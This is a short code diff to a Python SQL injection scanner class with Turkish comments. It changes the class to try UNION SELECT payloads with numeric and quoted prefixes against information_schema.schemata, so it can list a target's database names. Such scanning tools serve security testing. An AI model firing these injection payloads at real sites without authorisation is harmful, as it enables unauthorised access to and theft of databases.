@@ -356,9 +356,14 @@ class SQLiScanner:
             payload_parts[0] = 'schema_name'
             payload_str = ','.join(payload_parts)
             
-            payload = f"1' UNION SELECT {payload_str} FROM information_schema.schemata--"
-            test_url = self._inject_payload(url, param_name, payload)
-            response = self.session.get(test_url, timeout=self.timeout)
+            # Hem numeric hem string dene
+            for prefix in ["55", "55'", "1'"]:
+                payload = f"{prefix} UNION SELECT {payload_str} FROM information_schema.schemata--"
+                test_url = self._inject_payload(url, param_name, payload)
+                response = self.session.get(test_url, timeout=self.timeout)
+                
+                if response.status_code != 200:
+                    continue
             
             # Database isimlerini bul
             db_pattern = r'\b([a-zA-Z0-9_]{3,64})\b'
